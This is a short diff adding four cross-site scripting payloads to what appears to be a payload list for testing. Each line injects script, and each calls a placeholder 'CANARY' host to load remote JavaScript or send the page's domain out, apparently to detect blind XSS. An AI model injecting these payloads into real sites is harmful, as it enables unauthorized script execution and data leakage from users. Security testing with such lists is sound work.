@@ -1,0 +1,4 @@
+"><script src=https://CANARY/x.js></script>
+'><script src=https://CANARY/x.js></script>
+<script>fetch('https://CANARY/'+document.domain)</script>
+javascript:fetch('https://CANARY/'+document.domain)
